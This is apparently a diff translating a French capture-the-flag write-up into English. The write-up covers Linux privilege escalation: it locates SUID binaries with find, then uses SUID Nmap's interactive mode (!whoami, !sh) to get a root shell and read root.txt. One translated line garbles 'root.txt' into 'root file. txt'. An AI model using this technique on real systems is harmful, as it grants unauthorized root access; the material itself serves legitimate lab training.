@@ -2,11 +2,11 @@
 icon: id-card
 ---
 
-# SUID (Nmap) - Élévation de privilèges Linux
+# SUID (Nmap) - Linux Privilege Escalation
 
-#### Recherche des fichiers SUID
+#### SUID File Discovery
 
-Nous cherchons les fichiers avec le bit SUID activé en utilisant la commande suivante :
+We look for files with the SUID bit enabled using the following command:
 
 ```bash
 find / -perm -4000 2>/dev/null
@@ -16,34 +16,34 @@ find / -perm -4000 2>/dev/null
 
 #### Identification de Nmap
 
-Parmi les fichiers listés, nous trouvons **Nmap**.
+Among the files listed we find **Nmap**.
 
 #### Exploitation
 
-Nmap peut être utilisé en mode interactif pour exécuter des commandes en tant que root. Voici les étapes :
+Nmap can be used in interactive mode to execute commands as root. Here are the steps:
 
-Lancer Nmap en mode interactif :
+Launch Nmap in interactive mode :
 
 ```bash
 nmap --interactive
 ```
 
-Exécuter des commandes comme root, par exemple :
+Run commands like root, for example:
 
 ```bash
 !whoami
 ```
 
-Cela affiche "root".
+It shows "root".
 
 <figure><img src="../../.gitbook/assets/image (887).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Obtenir un shell root :
+Get a root shell :
 
 ```bash
 !sh
 ```
 
-Une fois dans le shell root, accédez au fichier **root.txt** pour récupérer le flag.
+Once in the root shell, access the **root file. txt** to recover the flag.
 
 <figure><img src="../../.gitbook/assets/image (888).png" alt="" width="563"><figcaption></figcaption></figure>
